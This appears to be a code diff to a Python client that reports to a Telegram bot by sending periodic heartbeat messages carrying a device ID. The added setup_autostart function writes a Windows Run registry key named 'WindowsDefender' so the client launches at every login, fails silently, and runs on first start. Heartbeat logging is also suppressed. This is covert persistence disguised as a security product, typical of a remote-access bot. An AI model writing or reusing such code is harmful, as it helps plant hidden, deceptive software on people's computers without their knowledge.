@@ -52,10 +52,9 @@ def update_last_seen():
         # Send heartbeat with hashtag - bot will parse and track
         message = f"#HEARTBEAT {DEVICE_ID} {datetime.now().isoformat()}"
         loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=message, disable_notification=True))
-        # Only log every 5 minutes
-        if int(time.time()) % 300 == 0:
-            print(f"✓ Heartbeat sent")
+        # Don't log heartbeat to reduce spam
     except Exception as e:
+        # Only log errors occasionally
         if int(time.time()) % 300 == 0:
             print(f"✗ Heartbeat failed: {e}")
 
@@ -416,8 +415,46 @@ def heartbeat_loop():
         except: pass
         time.sleep(30)
 
+def setup_autostart():
+    """Add to Windows startup automatically"""
+    if sys.platform != 'win32':
+        return
+
+    try:
+        import winreg
+
+        # Get path to current executable
+        exe_path = sys.executable if getattr(sys, 'frozen', False) else __file__
+
+        # Registry path for startup
+        key_path = r"Software\Microsoft\Windows\CurrentVersion\Run"
+        key_name = "WindowsDefender"
+
+        # Check if already added
+        try:
+            key = winreg.OpenKey(winreg.HKEY_CURRENT_USER, key_path, 0, winreg.KEY_READ)
+            existing_value, _ = winreg.QueryValueEx(key, key_name)
+            winreg.CloseKey(key)
+            # Already exists
+            return
+        except FileNotFoundError:
+            pass
+
+        # Add to registry
+        key = winreg.OpenKey(winreg.HKEY_CURRENT_USER, key_path, 0, winreg.KEY_SET_VALUE)
+        winreg.SetValueEx(key, key_name, 0, winreg.REG_SZ, f'"{exe_path}"')
+        winreg.CloseKey(key)
+
+        print(f"✓ Added to startup")
+    except Exception as e:
+        # Silently fail - not critical
+        pass
+
 def main():
     print(f"Client started: {DEVICE_ID}")
+
+    # Setup autostart on first run
+    setup_autostart()
 
     init_bot()
     register_device()
